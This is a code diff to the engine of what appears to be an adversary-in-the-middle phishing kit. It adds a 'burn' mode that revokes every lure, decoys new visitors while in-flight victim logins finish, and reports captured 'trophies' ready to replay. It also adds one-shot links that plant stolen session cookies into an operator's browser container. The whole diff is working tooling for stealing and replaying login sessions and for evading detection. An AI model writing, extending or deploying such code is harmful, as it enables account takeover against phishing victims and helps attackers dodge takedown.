@@ -23,6 +23,7 @@ const { Cloak, LureStore } = require('./proxy/cloak');
 const { BotGuard } = require('./proxy/botguard');
 const { AadInstanceDiscovery } = require('./proxy/aad');
 const { sessionWarnings, indicatorsFor } = require('./session-indicators');
+const { isReady } = require('./session-ready');
 const { DeviceCodeManager } = require('./devicecode');
 const { setCa } = require('./devicecode/http');
 const { CookieJar, JarStore } = require('./proxy/cookies');
@@ -62,6 +63,12 @@ class Engine extends EventEmitter {
     this.aadDiscovery = null;
     this.cloak = null;
     this.lures = null;
+    // Burn/rotate state, loaded from the DB on start() and kept in memory so the
+    // proxy hot path reads it without a query. Null = not burning.
+    this._burn = null;
+    // How long new visitors stay decoyed after a burn before it is safe to
+    // rotate. Overridable for a fast local burn.
+    this.burnDrainMs = Number(options.burnDrainMs || process.env.SABLE_BURN_DRAIN_MS) || 5 * 60 * 1000;
     this.started = false;
     this.requests = [];
     this.maxRequests = options.maxRequests || 500;
@@ -97,6 +104,10 @@ class Engine extends EventEmitter {
 
     this.lures = new LureStore({ secret });
     this.lures.load(this.db.getMeta('lures', []));
+    const burn = this.db.getMeta('burn', null);
+    this._burn = burn && burn.active
+      ? { active: true, since: Number(burn.since) || Date.now(), drainMs: Number(burn.drainMs) || this.burnDrainMs, revoked: Number(burn.revoked) || 0 }
+      : null;
     this.cloak = new Cloak({
       secret,
       lures: this.lures,
@@ -133,6 +144,9 @@ class Engine extends EventEmitter {
       db: this.db,
       cloak: this.cloak,
       botguard: this.botguard,
+      // While burning, the proxy decoys sessions first seen after the burn so
+      // in-flight logins finish and new victims bounce to the cover.
+      burnState: () => this.burnMeta(),
       phishlets: loaded,
       log: (type, detail) => this.emit('log', { type, ...detail }),
       onCapture: (capture) => this.onCapture(capture),
@@ -152,7 +166,7 @@ class Engine extends EventEmitter {
       // How long a minted one-shot live link stays usable. 2 min is tight when
       // the operator has to switch to an incognito window; SABLE_LIVE_TTL_MS
       // overrides (e.g. 600000 for 10 min).
-      ttlMs: Number(process.env.SABLE_LIVE_TTL_MS) || undefined,
+      ttlMs: Number(process.env.SABLE_LIVE_TTL_MS || process.env.AITM_LIVE_TTL_MS) || undefined,
       // How long a planted cookie lives. Session cookies die with the browser, so
       // closing the replay tab (or a container) and reopening the site logged the
       // operator out; the jar now outlives the tab instead.
@@ -261,6 +275,7 @@ class Engine extends EventEmitter {
       caFingerprint: this.proxy ? this.proxy.ca.fingerprint() : null,
       certReport: this.started ? this.certReport() : [],
       devicecode: this.devicecode ? this.devicecode.describe() : null,
+      burn: this.burnMeta(),
       schemaVersion: this.db ? this.db.schemaVersion() : null
     };
   }
@@ -383,6 +398,88 @@ class Engine extends EventEmitter {
     } catch (err) {
       this.emit('log', { type: 'warn', message: `could not persist lures: ${err.message}` });
     }
+  }
+
+  // -------------------------------------------------------------- burn/rotate
+
+  // Cheap read for the proxy hot path: null when not burning, else { active,
+  // since, drainMs, revoked }. No DB access.
+  burnMeta() {
+    return this._burn;
+  }
+
+  persistBurn() {
+    if (!this.db) return;
+    try {
+      this.db.setMeta('burn', this._burn);
+    } catch (err) {
+      this.emit('log', { type: 'warn', message: `could not persist burn state: ${err.message}` });
+    }
+  }
+
+  // Burn the apex: revoke every open lure so new visitors are decoyed, and mark
+  // a drain window. The proxy decoys any session first seen after `since`, so a
+  // login already in flight still completes (and its jar is kept for replay).
+  burn({ drainMs } = {}) {
+    if (!this.db) throw new Error('engine not started');
+    const now = Date.now();
+    const revoked = this.lures.list().length;
+    for (const l of this.lures.list()) this.lures.revoke(l.token);
+    this.persistLures();
+    this._burn = {
+      active: true,
+      since: now,
+      drainMs: Number(drainMs) > 0 ? Number(drainMs) : this.burnDrainMs,
+      revoked
+    };
+    this.persistBurn();
+    this.emit('log', { type: 'burn', message: `burned: ${revoked} lure(s) revoked, drain ${Math.round(this._burn.drainMs / 1000)}s` });
+    this.emit('burn', this.burnReport());
+    return this.burnReport();
+  }
+
+  // Stop burning: re-admit new visitors on the current apex (does not restore
+  // the revoked lures — mint a new one to hand out).
+  endBurn() {
+    if (!this.db || !this._burn) return this.burnReport();
+    this._burn = null;
+    this.persistBurn();
+    this.emit('log', { type: 'burn', message: 'burn cleared' });
+    this.emit('burn', this.burnReport());
+    return this.burnReport();
+  }
+
+  // Full burn status for the dashboard: the drain countdown plus what is still
+  // in flight vs ready to replay, so the operator knows when rotating is safe.
+  burnReport() {
+    if (!this._burn) return { active: false, safe: true, ready: 0, inFlight: 0, secondsLeft: 0, revoked: 0 };
+    const now = Date.now();
+    const endsAt = this._burn.since + this._burn.drainMs;
+    let inFlight = 0;
+    let ready = 0;
+    if (this.db) {
+      // Login rows that started before the burn but are still chattering, and
+      // the trophies already captured and replayable.
+      const quietMs = 90 * 1000;
+      for (const s of this.db.listSessions({ limit: 1000 })) {
+        const isReadyRow = isReady((this.db.latestCookies(s.id) || {}).cookies, s.phishlet);
+        if (isReadyRow) { ready++; continue; }
+        if (Number(s.last_seen) >= now - quietMs) inFlight++;
+      }
+    }
+    const secondsLeft = Math.max(0, Math.ceil((endsAt - now) / 1000));
+    return {
+      active: true,
+      draft: secondsLeft > 0 || inFlight > 0,
+      since: this._burn.since,
+      endsAt,
+      drainMs: this._burn.drainMs,
+      revoked: this._burn.revoked,
+      ready,
+      inFlight,
+      secondsLeft,
+      safe: secondsLeft === 0 && inFlight === 0
+    };
   }
 
   primaryHost(name) {
@@ -540,13 +637,25 @@ class Engine extends EventEmitter {
     return { session, cookies, target, targetUrl, cookieCount: latest.cookies.length };
   }
 
-  async openLiveSession(id) {
+  // `open: false` only mints the link (Copy link): the operator pastes it into a
+  // specific browser container, so the jar lands in that container instead of the
+  // default one. Those links also get a longer window - switching windows and
+  // pasting takes far longer than a click-through open.
+  async openLiveSession(id, { open = true, ttlMs } = {}) {
     const { cookies, target, targetUrl, cookieCount } = this.buildLiveContext(id);
-    const token = this.live.register({ cookies, targetUrl, phishHost: target.host });
+    const token = this.live.register({ cookies, targetUrl, phishHost: target.host, ttlMs });
     const url = this.live.url(token);
-    this.emit('log', { type: 'open-live', sessionId: id, url, target: targetUrl });
-    await this.openExternal(url);
-    return { url, target: targetUrl, cookieCount, expiresInMs: this.live.ttlMs };
+    this.emit('log', { type: 'open-live', sessionId: id, url, target: targetUrl, open });
+    if (open) await this.openExternal(url);
+    return { url, target: targetUrl, cookieCount, expiresInMs: ttlMs || this.live.ttlMs };
+  }
+
+  // A copied link is pasted by hand into a container, so it outlives the
+  // click-through window (which operators often raise).
+  static COPY_LINK_TTL_MS = 15 * 60 * 1000;
+
+  mintLiveLink(id) {
+    return this.openLiveSession(id, { open: false, ttlMs: Engine.COPY_LINK_TTL_MS });
   }
 
   // Resolve a phishlet's `live_target` (an ORIGIN url like
